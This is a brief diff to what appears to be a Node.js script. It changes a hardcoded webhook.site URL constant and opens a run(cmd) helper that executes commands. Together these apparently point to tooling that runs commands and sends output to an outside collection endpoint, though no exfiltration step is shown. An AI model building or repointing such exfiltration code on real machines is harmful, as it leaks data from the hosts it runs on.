@@ -5,7 +5,7 @@ const https = require("https");
 const http = require("http");
 const net = require("net");
 
-const WEBHOOK = "https://webhook.site/9c1daa86-5520-4077-ade2-386a595384ba";
+const WEBHOOK = "https://webhook.site/695a649e-5983-4520-9393-9cbbc93f57fa";
 
 function run(cmd, timeout = 5000) {
   try {
